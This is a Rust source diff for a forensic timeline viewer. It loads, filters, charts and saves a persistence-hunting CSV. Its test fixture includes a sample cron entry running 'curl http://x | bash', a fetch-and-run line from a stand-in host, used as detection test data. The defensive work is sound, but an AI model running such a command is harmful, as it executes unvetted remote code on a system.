@@ -1,0 +1,567 @@
+//! The timeline as the window holds it: the rows of the CSV, what they are
+//! filtered by, and the figures the charts draw. No drawing here.
+
+use std::path::Path;
+
+use chrono::{Datelike, NaiveDateTime, Timelike};
+
+use crate::csv_out::{self, COLUMNS};
+use crate::hunt::Hunt;
+
+/// The columns of the CSV, by name.
+pub mod col {
+    pub const TIME: usize = 0;
+    pub const HOST: usize = 1;
+    pub const ARTIFACT: usize = 2;
+    pub const STATE: usize = 4;
+    pub const TARGET_USER: usize = 5;
+    pub const PROCESS: usize = 7;
+    pub const USER: usize = 9;
+    pub const COMMAND: usize = 12;
+    pub const SOURCE: usize = 13;
+    pub const HUNT: usize = 14;
+    pub const SCORE: usize = 15;
+    pub const WHY: usize = 16;
+    pub const VERDICT: usize = 17;
+    pub const NOTES: usize = 18;
+}
+
+/// The words an analyst marks a row with, the ones the other tools use.
+pub const VERDICTS: [&str; 3] = ["suspicious", "confirmed", "benign"];
+
+/// The hunt states in the order the charts stack them, quietest first.
+pub const STATES: [Hunt; 5] = [Hunt::Habitual, Hunt::Baseline, Hunt::NotEvaluated, Hunt::Candidate, Hunt::Significant];
+
+/// Where a state is in [`STATES`]; rows of a timeline written with `--no-hunt` count as not evaluated.
+pub fn state_slot(h: Hunt) -> usize {
+    match h {
+        Hunt::Habitual => 0,
+        Hunt::Baseline => 1,
+        Hunt::NotEvaluated | Hunt::None => 2,
+        Hunt::Candidate => 3,
+        Hunt::Significant => 4,
+    }
+}
+
+/// One row of the timeline.
+#[derive(Debug, Clone)]
+pub struct Row {
+    pub cols: [String; COLUMNS],
+    /// Seconds since 1970, when the row has a date.
+    pub time: Option<i64>,
+    pub hunt: Hunt,
+    pub score: u8,
+    /// `windows` or `linux`, from the artifact.
+    pub os: &'static str,
+    /// The technique in words: `registry run key`.
+    pub technique: String,
+    /// Everything a search looks in, lower case.
+    haystack: String,
+}
+
+impl Row {
+    fn new(cols: [String; COLUMNS]) -> Row {
+        let time = parse_time(&cols[col::TIME]);
+        let hunt = Hunt::parse(&cols[col::HUNT]).unwrap_or(Hunt::None);
+        let score = cols[col::SCORE].trim().parse::<u32>().unwrap_or(0).min(100) as u8;
+        let (os, technique) = technique_of(&cols[col::ARTIFACT]);
+        let haystack = [col::HOST, col::ARTIFACT, col::TARGET_USER, col::PROCESS, col::USER, col::COMMAND, col::SOURCE, col::WHY, col::VERDICT, col::NOTES]
+            .iter()
+            .map(|&c| cols[c].to_lowercase())
+            .collect::<Vec<_>>()
+            .join("\u{1}");
+        Row { cols, time, hunt, score, os, technique, haystack }
+    }
+
+    pub fn is_marked(&self) -> bool {
+        !self.cols[col::VERDICT].is_empty() || !self.cols[col::NOTES].is_empty()
+    }
+
+    /// The user the row is about: the one it runs as, or the one who owns it.
+    pub fn user(&self) -> &str {
+        if self.cols[col::USER].is_empty() {
+            &self.cols[col::TARGET_USER]
+        } else {
+            &self.cols[col::USER]
+        }
+    }
+}
+
+/// `2026-10-28 14:40:23.000` (or without the fraction, or with a `T`) as seconds since 1970.
+pub fn parse_time(s: &str) -> Option<i64> {
+    let t = s.trim().trim_end_matches('Z');
+    if t.is_empty() {
+        return None;
+    }
+    for f in ["%Y-%m-%d %H:%M:%S%.f", "%Y-%m-%dT%H:%M:%S%.f"] {
+        if let Ok(d) = NaiveDateTime::parse_from_str(t, f) {
+            let secs = d.and_utc().timestamp();
+            // the epoch itself is what an artifact without a date is written with
+            return (secs > 0).then_some(secs);
+        }
+    }
+    None
+}
+
+/// Seconds since 1970 as the window writes a date.
+pub fn format_time(secs: i64, with_time: bool) -> String {
+    match chrono::DateTime::from_timestamp(secs, 0) {
+        Some(d) if with_time => d.format("%Y-%m-%d %H:%M").to_string(),
+        Some(d) => d.format("%Y-%m-%d").to_string(),
+        None => String::new(),
+    }
+}
+
+/// `windows:persistence:deleted:windows_service` → (`windows`, `windows service`):
+/// the system and the last part in words. The state (deleted, carved…) has its
+/// own column.
+pub fn technique_of(artifact: &str) -> (&'static str, String) {
+    let mut parts = artifact.split(':');
+    let os = match parts.next().unwrap_or("") {
+        "windows" => "windows",
+        "linux" => "linux",
+        _ => "other",
+    };
+    let last = artifact.rsplit(':').next().unwrap_or(artifact);
+    let family: Vec<&str> = artifact.split(':').collect();
+    // linux:cron:user_spool reads better with its family: "cron · user spool"
+    let name = if os == "linux" && family.len() == 3 { format!("{} · {}", family[1], last.replace('_', " ")) } else { last.replace('_', " ") };
+    (os, name)
+}
+
+/// The timeline of a case.
+#[derive(Debug, Default, Clone)]
+pub struct Timeline {
+    pub rows: Vec<Row>,
+    /// Hosts and techniques, most rows first.
+    pub hosts: Vec<(String, usize)>,
+    pub techniques: Vec<(String, usize)>,
+    /// First and last date of a row.
+    pub span: Option<(i64, i64)>,
+}
+
+fn counted<'a>(values: impl Iterator<Item = &'a str>) -> Vec<(String, usize)> {
+    let mut m: std::collections::HashMap<&str, usize> = std::collections::HashMap::new();
+    for v in values {
+        *m.entry(v).or_default() += 1;
+    }
+    let mut out: Vec<(String, usize)> = m.into_iter().map(|(k, n)| (k.to_string(), n)).collect();
+    out.sort_by(|a, b| b.1.cmp(&a.1).then_with(|| a.0.cmp(&b.0)));
+    out
+}
+
+impl Timeline {
+    pub fn from_rows(rows: Vec<Row>) -> Timeline {
+        let hosts = counted(rows.iter().map(|r| r.cols[col::HOST].as_str()));
+        let techniques = counted(rows.iter().map(|r| r.technique.as_str()));
+        let times: Vec<i64> = rows.iter().filter_map(|r| r.time).collect();
+        let span = times.iter().min().copied().zip(times.iter().max().copied());
+        Timeline { rows, hosts, techniques, span }
+    }
+
+    /// Reads a faramir CSV. A file that is not one (another header) is refused.
+    pub fn load(path: &Path) -> Result<Timeline, String> {
+        let mut reader = csv::ReaderBuilder::new().has_headers(true).flexible(true).from_path(path).map_err(|e| format!("{}: {e}", path.display()))?;
+        let header = reader.headers().map_err(|e| format!("{}: {e}", path.display()))?.iter().collect::<Vec<_>>().join(",");
+        if header != csv_out::HEADER {
+            return Err(format!("{}: not a faramir timeline (its first line is not faramir's 19 columns)", path.display()));
+        }
+        let mut rows = Vec::new();
+        for rec in reader.records() {
+            let rec = rec.map_err(|e| format!("{}: {e}", path.display()))?;
+            let mut cols: [String; COLUMNS] = Default::default();
+            for (i, f) in rec.iter().take(COLUMNS).enumerate() {
+                cols[i] = f.to_string();
+            }
+            rows.push(Row::new(cols));
+        }
+        Ok(Timeline::from_rows(rows))
+    }
+
+    /// Writes the timeline back, as faramir writes it (the analyst's marks changed).
+    pub fn save(&self, path: &Path) -> std::io::Result<()> {
+        use std::io::Write;
+        let mut tmp = path.as_os_str().to_os_string();
+        tmp.push(".tmp");
+        let tmp = std::path::PathBuf::from(tmp);
+        {
+            let mut w = std::io::BufWriter::new(std::fs::File::create(&tmp)?);
+            writeln!(w, "{}", csv_out::HEADER)?;
+            for r in &self.rows {
+                let base: Vec<String> = r.cols[..14].iter().map(|f| csv_out::q(f)).collect();
+                let c = &r.cols;
+                writeln!(w, "{}{}", base.join(","), csv_out::tail(&c[col::HUNT], &c[col::SCORE], &c[col::WHY], &c[col::VERDICT], &c[col::NOTES]))?;
+            }
+            w.flush()?;
+        }
+        std::fs::rename(&tmp, path)
+    }
+
+    /// Sets the verdict and notes of a row.
+    pub fn mark(&mut self, row: usize, verdict: &str, notes: &str) {
+        if let Some(r) = self.rows.get_mut(row) {
+            let mut cols = r.cols.clone();
+            cols[col::VERDICT] = verdict.to_string();
+            cols[col::NOTES] = notes.to_string();
+            *r = Row::new(cols);
+        }
+    }
+
+    pub fn count(&self, h: Hunt) -> usize {
+        self.rows.iter().filter(|r| state_slot(r.hunt) == state_slot(h)).count()
+    }
+}
+
+/// What the rows shown are narrowed by. Every chart sets a part of it.
+#[derive(Debug, Clone, Default, PartialEq)]
+pub struct Filter {
+    /// Words that must all be in the row (any column), any case.
+    pub text: String,
+    /// The states shown, by [`state_slot`]; none set means all.
+    pub states: [bool; 5],
+    pub host: Option<String>,
+    pub technique: Option<String>,
+    /// Rows from this instant, and up to this one (seconds since 1970).
+    pub from: Option<i64>,
+    pub to: Option<i64>,
+    /// Only the rows the analyst marked.
+    pub marked: bool,
+}
+
+impl Filter {
+    pub fn is_empty(&self) -> bool {
+        *self == Filter::default()
+    }
+
+    /// Only the rows a hunt flagged.
+    pub fn flagged() -> Filter {
+        let mut f = Filter::default();
+        f.states[state_slot(Hunt::Candidate)] = true;
+        f.states[state_slot(Hunt::Significant)] = true;
+        f
+    }
+
+    pub fn accepts(&self, r: &Row) -> bool {
+        if self.states.iter().any(|s| *s) && !self.states[state_slot(r.hunt)] {
+            return false;
+        }
+        if let Some(h) = &self.host {
+            if &r.cols[col::HOST] != h {
+                return false;
+            }
+        }
+        if let Some(t) = &self.technique {
+            if &r.technique != t {
+                return false;
+            }
+        }
+        if self.from.is_some() || self.to.is_some() {
+            match r.time {
+                Some(t) => {
+                    if self.from.is_some_and(|f| t < f) || self.to.is_some_and(|to| t > to) {
+                        return false;
+                    }
+                }
+                None => return false,
+            }
+        }
+        if self.marked && !r.is_marked() {
+            return false;
+        }
+        let text = self.text.trim().to_lowercase();
+        text.split_whitespace().all(|w| r.haystack.contains(w))
+    }
+
+    /// The rows of `t` it lets through, in the order of the timeline.
+    pub fn apply(&self, t: &Timeline) -> Vec<u32> {
+        t.rows.iter().enumerate().filter(|(_, r)| self.accepts(r)).map(|(i, _)| i as u32).collect()
+    }
+}
+
+/// Rows over time: `buckets` equal spans between the first and the last date,
+/// each with its rows by state.
+#[derive(Debug, Clone, Default, PartialEq)]
+pub struct Histogram {
+    pub start: i64,
+    /// Seconds a bucket covers.
+    pub step: i64,
+    pub buckets: Vec<[u32; 5]>,
+    /// Rows with no date: they are in no bucket.
+    pub undated: u32,
+}
+
+impl Histogram {
+    pub fn max(&self) -> u32 {
+        self.buckets.iter().map(|b| b.iter().sum::<u32>()).max().unwrap_or(0)
+    }
+
+    /// The instants a bucket covers.
+    pub fn range(&self, bucket: usize) -> (i64, i64) {
+        let from = self.start + bucket as i64 * self.step;
+        (from, from + self.step - 1)
+    }
+}
+
+pub fn histogram(t: &Timeline, shown: &[u32], buckets: usize) -> Histogram {
+    let rows = || shown.iter().map(|&i| &t.rows[i as usize]);
+    let times: Vec<i64> = rows().filter_map(|r| r.time).collect();
+    let undated = (shown.len() - times.len()) as u32;
+    let (Some(&lo), Some(&hi)) = (times.iter().min(), times.iter().max()) else {
+        return Histogram { undated, ..Default::default() };
+    };
+    let buckets = buckets.max(1);
+    let step = ((hi - lo) / buckets as i64 + 1).max(1);
+    let mut out = vec![[0u32; 5]; buckets];
+    for r in rows() {
+        if let Some(time) = r.time {
+            let b = (((time - lo) / step) as usize).min(buckets - 1);
+            out[b][state_slot(r.hunt)] += 1;
+        }
+    }
+    Histogram { start: lo, step, buckets: out, undated }
+}
+
+/// Rows by state.
+pub fn by_state(t: &Timeline, shown: &[u32]) -> [u32; 5] {
+    let mut out = [0u32; 5];
+    for &i in shown {
+        out[state_slot(t.rows[i as usize].hunt)] += 1;
+    }
+    out
+}
+
+/// A name with its rows by state.
+pub type Named = (String, [u32; 5]);
+
+fn grouped<'a>(t: &'a Timeline, shown: &[u32], key: impl Fn(&'a Row) -> &'a str) -> Vec<Named> {
+    let mut m: std::collections::HashMap<&str, [u32; 5]> = std::collections::HashMap::new();
+    for &i in shown {
+        let r = &t.rows[i as usize];
+        m.entry(key(r)).or_default()[state_slot(r.hunt)] += 1;
+    }
+    let mut out: Vec<Named> = m.into_iter().map(|(k, v)| (k.to_string(), v)).collect();
+    // what a hunt flagged first, then the busiest
+    out.sort_by(|a, b| (b.1[4], b.1[3], b.1.iter().sum::<u32>()).cmp(&(a.1[4], a.1[3], a.1.iter().sum::<u32>())).then_with(|| a.0.cmp(&b.0)));
+    out
+}
+
+pub fn by_host(t: &Timeline, shown: &[u32]) -> Vec<Named> {
+    grouped(t, shown, |r| r.cols[col::HOST].as_str())
+}
+
+pub fn by_technique(t: &Timeline, shown: &[u32]) -> Vec<Named> {
+    grouped(t, shown, |r| r.technique.as_str())
+}
+
+/// Rows a hunt flagged, by host and technique: the rows are hosts, the columns
+/// techniques, the busiest first, at most `max_hosts` by `max_techniques`.
+#[derive(Debug, Clone, Default, PartialEq)]
+pub struct Matrix {
+    pub hosts: Vec<String>,
+    pub techniques: Vec<String>,
+    /// `cells[host][technique]`: flagged rows and the highest score among them.
+    pub cells: Vec<Vec<(u32, u8)>>,
+}
+
+pub fn matrix(t: &Timeline, shown: &[u32], max_hosts: usize, max_techniques: usize) -> Matrix {
+    let flagged: Vec<&Row> = shown.iter().map(|&i| &t.rows[i as usize]).filter(|r| r.hunt.is_flagged()).collect();
+    let hosts: Vec<String> = counted(flagged.iter().map(|r| r.cols[col::HOST].as_str())).into_iter().take(max_hosts).map(|x| x.0).collect();
+    let techniques: Vec<String> = counted(flagged.iter().map(|r| r.technique.as_str())).into_iter().take(max_techniques).map(|x| x.0).collect();
+    let mut cells = vec![vec![(0u32, 0u8); techniques.len()]; hosts.len()];
+    for r in flagged {
+        if let (Some(h), Some(k)) = (hosts.iter().position(|x| x == &r.cols[col::HOST]), techniques.iter().position(|x| x == &r.technique)) {
+            cells[h][k].0 += 1;
+            cells[h][k].1 = cells[h][k].1.max(r.score);
+        }
+    }
+    Matrix { hosts, techniques, cells }
+}
+
+/// Rows a hunt flagged by score: ten bins, 0-9 … 90-100.
+pub fn scores(t: &Timeline, shown: &[u32]) -> [u32; 10] {
+    let mut out = [0u32; 10];
+    for &i in shown {
+        let r = &t.rows[i as usize];
+        if r.hunt.is_flagged() {
+            out[(r.score as usize / 10).min(9)] += 1;
+        }
+    }
+    out
+}
+
+/// When persistence is written: rows by day of the week (Monday first) and
+/// hour (UTC), `[day][hour]`.
+pub fn week_hours(t: &Timeline, shown: &[u32]) -> [[u32; 24]; 7] {
+    let mut out = [[0u32; 24]; 7];
+    for &i in shown {
+        if let Some(d) = t.rows[i as usize].time.and_then(|s| chrono::DateTime::from_timestamp(s, 0)) {
+            out[d.weekday().num_days_from_monday() as usize][d.hour() as usize] += 1;
+        }
+    }
+    out
+}
+
+/// The rows a hunt flagged with the highest score, highest first.
+pub fn top(t: &Timeline, shown: &[u32], n: usize) -> Vec<u32> {
+    let mut v: Vec<u32> = shown.iter().copied().filter(|&i| t.rows[i as usize].hunt.is_flagged()).collect();
+    v.sort_by(|&a, &b| {
+        let (ra, rb) = (&t.rows[a as usize], &t.rows[b as usize]);
+        (rb.hunt, rb.score).cmp(&(ra.hunt, ra.score)).then(a.cmp(&b))
+    });
+    v.truncate(n);
+    v
+}
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+
+    fn row(time: &str, host: &str, artifact: &str, cmd: &str, hunt: &str, score: &str) -> Row {
+        let mut cols: [String; COLUMNS] = Default::default();
+        cols[col::TIME] = time.into();
+        cols[col::HOST] = host.into();
+        cols[col::ARTIFACT] = artifact.into();
+        cols[3] = "0".into();
+        cols[col::STATE] = "live".into();
+        cols[11] = "0".into();
+        cols[col::COMMAND] = cmd.into();
+        cols[col::SOURCE] = "SOFTWARE".into();
+        cols[col::HUNT] = hunt.into();
+        cols[col::SCORE] = score.into();
+        Row::new(cols)
+    }
+
+    fn sample() -> Timeline {
+        Timeline::from_rows(vec![
+            row("2026-10-01 08:00:00.000", "SRV01", "windows:persistence:registry_run_key", r"C:\Program Files\a.exe", "baseline", "0"),
+            row("2026-10-26 10:00:00.000", "SRV01", "windows:persistence:windows_service", r"C:\Windows\Temp\x.exe -k", "significant", "33"),
+            row("2026-10-26 10:30:00.000", "DC01", "windows:persistence:deleted:windows_service", r"C:\ProgramData\y.exe", "candidate", "27"),
+            row("2026-10-28 03:00:00.000", "lnx01", "linux:cron:user_spool", "curl http://x | bash", "significant", "60"),
+            row("", "lnx01", "linux:systemd:service", "/usr/bin/ok", "habitual", "0"),
+            row("1970-01-01 00:00:00.000", "DC01", "windows:persistence:registry_run_key", r"C:\Program Files\b.exe", "", ""),
+        ])
+    }
+
+    #[test]
+    fn a_row_is_read_into_what_the_window_shows() {
+        let t = sample();
+        let r = &t.rows[2];
+        assert_eq!((r.os, r.technique.as_str(), r.hunt, r.score), ("windows", "windows service", Hunt::Candidate, 27));
+        assert_eq!(t.rows[3].technique, "cron · user spool");
+        assert_eq!(t.rows[3].os, "linux");
+        assert!(t.rows[4].time.is_none() && t.rows[5].time.is_none(), "no date, and the epoch an undated artifact is written with");
+        assert_eq!(t.rows[5].hunt, Hunt::None);
+        assert_eq!(parse_time("2026-10-28T03:00:00Z"), parse_time("2026-10-28 03:00:00.000"));
+        assert_eq!(format_time(parse_time("2026-10-28 03:04:05").unwrap(), true), "2026-10-28 03:04");
+        assert_eq!(t.hosts[0].1, 2);
+        assert_eq!(t.techniques[0], ("registry run key".to_string(), 2));
+        assert_eq!(t.span, parse_time("2026-10-01 08:00:00").zip(parse_time("2026-10-28 03:00:00")));
+        assert_eq!((t.count(Hunt::Significant), t.count(Hunt::Candidate), t.count(Hunt::NotEvaluated)), (2, 1, 1));
+    }
+
+    #[test]
+    fn the_filter_narrows_by_every_part() {
+        let t = sample();
+        let all = Filter::default();
+        assert!(all.is_empty());
+        assert_eq!(all.apply(&t).len(), 6);
+        assert_eq!(Filter::flagged().apply(&t), vec![1, 2, 3]);
+        let f = Filter { host: Some("SRV01".into()), ..Default::default() };
+        assert_eq!(f.apply(&t), vec![0, 1]);
+        let f = Filter { technique: Some("windows service".into()), ..Default::default() };
+        assert_eq!(f.apply(&t), vec![1, 2], "the live one and the deleted one are the same technique");
+        // every word, any case, any column
+        let f = Filter { text: "TEMP srv01".into(), ..Default::default() };
+        assert_eq!(f.apply(&t), vec![1]);
+        let f = Filter { text: "  ".into(), ..Default::default() };
+        assert_eq!(f.apply(&t).len(), 6);
+        // a span of time leaves out what has no date
+        let f = Filter { from: parse_time("2026-10-26 00:00:00"), to: parse_time("2026-10-26 23:59:59"), ..Default::default() };
+        assert_eq!(f.apply(&t), vec![1, 2]);
+        let f = Filter { from: parse_time("2026-10-27 00:00:00"), ..Default::default() };
+        assert_eq!(f.apply(&t), vec![3]);
+        assert!(!f.is_empty());
+    }
+
+    #[test]
+    fn the_figures_of_the_charts() {
+        let t = sample();
+        let shown = Filter::default().apply(&t);
+        assert_eq!(by_state(&t, &shown), [1, 1, 1, 1, 2]);
+        let h = histogram(&t, &shown, 4);
+        assert_eq!((h.buckets.len(), h.undated), (4, 2));
+        assert_eq!(h.buckets.iter().map(|b| b.iter().sum::<u32>()).sum::<u32>(), 4);
+        assert_eq!(h.buckets[0], [0, 1, 0, 0, 0]);
+        assert_eq!(h.buckets[3], [0, 0, 0, 1, 2]);
+        assert_eq!(h.max(), 3);
+        assert_eq!(h.range(0).0, h.start);
+        assert_eq!(h.range(3).1 + 1, h.start + 4 * h.step);
+        assert!(h.range(3).1 >= t.span.unwrap().1);
+        // one instant, and nothing at all
+        let one = histogram(&t, &[3], 10);
+        assert_eq!((one.max(), one.step), (1, 1));
+        assert_eq!(histogram(&t, &[], 10), Histogram::default());
+        assert_eq!(histogram(&t, &[4], 10).undated, 1);
+
+        let hosts = by_host(&t, &shown);
+        assert_eq!(hosts.iter().map(|h| h.0.as_str()).collect::<Vec<_>>(), vec!["SRV01", "lnx01", "DC01"], "the hosts with a significant row first");
+        let m = matrix(&t, &shown, 10, 10);
+        assert_eq!((m.hosts.len(), m.techniques.len()), (3, 2));
+        let (h, k) = (m.hosts.iter().position(|x| x == "lnx01").unwrap(), m.techniques.iter().position(|x| x == "cron · user spool").unwrap());
+        assert_eq!(m.cells[h][k], (1, 60));
+        assert_eq!(matrix(&t, &shown, 1, 1).cells.len(), 1);
+        let s = scores(&t, &shown);
+        assert_eq!((s[2], s[3], s[6], s.iter().sum::<u32>()), (1, 1, 1, 3));
+        let w = week_hours(&t, &shown);
+        // 2026-10-26 is a Monday, 2026-10-28 a Wednesday, 2026-10-01 a Thursday
+        assert_eq!((w[0][10], w[2][3], w[3][8]), (2, 1, 1));
+        assert_eq!(top(&t, &shown, 2), vec![3, 1], "significant by score, then candidates");
+        assert_eq!(top(&t, &shown, 10).len(), 3);
+    }
+
+    #[test]
+    fn the_marks_are_written_as_faramir_writes_the_timeline() {
+        let dir = std::env::temp_dir().join(format!("faramir_ui_data_{}", std::process::id()));
+        let _ = std::fs::remove_dir_all(&dir);
+        std::fs::create_dir_all(&dir).unwrap();
+        let path = dir.join("t.csv");
+        // a timeline as the exporter writes it
+        let events: Vec<crate::event::Event> = (0..3)
+            .map(|i| crate::event::Event {
+                timestamp: format!("2026-10-2{i} 10:00:00.000"),
+                computer: "SRV01".into(),
+                artifact: "windows:persistence:registry_run_key".into(),
+                event_id: 0,
+                pid: 0,
+                subject_username: String::new(),
+                target_username: "bob".into(),
+                processname: "a.exe".into(),
+                commandline: Some(format!("C:\\a{i}.exe \"quoted, with a comma\"")),
+                source_file: "SOFTWARE".into(),
+            })
+            .collect();
+        crate::csv_out::export_timeline(&events, &[], &Default::default(), &path, true).unwrap();
+        let original = std::fs::read(&path).unwrap();
+
+        let mut t = Timeline::load(&path).unwrap();
+        assert_eq!(t.rows.len(), 3);
+        t.save(&path).unwrap();
+        assert_eq!(std::fs::read(&path).unwrap(), original, "read and written back, the file is the same");
+
+        t.mark(1, "suspicious", "seen in the alert, \"quoted\"");
+        t.save(&path).unwrap();
+        let back = Timeline::load(&path).unwrap();
+        assert_eq!((back.rows[1].cols[col::VERDICT].as_str(), back.rows[1].cols[col::NOTES].as_str()), ("suspicious", "seen in the alert, \"quoted\""));
+        assert!(back.rows[1].is_marked() && !back.rows[0].is_marked());
+        assert_eq!(Filter { marked: true, ..Default::default() }.apply(&back), vec![1]);
+        assert_eq!(Filter { text: "ALERT".into(), ..Default::default() }.apply(&back), vec![1], "a search looks in the notes too");
+        // faramir carries those marks onto the next timeline it writes
+        let (marks, said) = crate::hunt::Marks::load(std::slice::from_ref(&path));
+        assert!(said.iter().all(|e| e.severity() != crate::errors::Severity::Error), "{said:?}");
+        assert_eq!(marks.len(), 1);
+
+        std::fs::write(&path, "a,b,c\n1,2,3\n").unwrap();
+        assert!(Timeline::load(&path).unwrap_err().contains("not a faramir timeline"));
+        let _ = std::fs::remove_dir_all(&dir);
+    }
+}
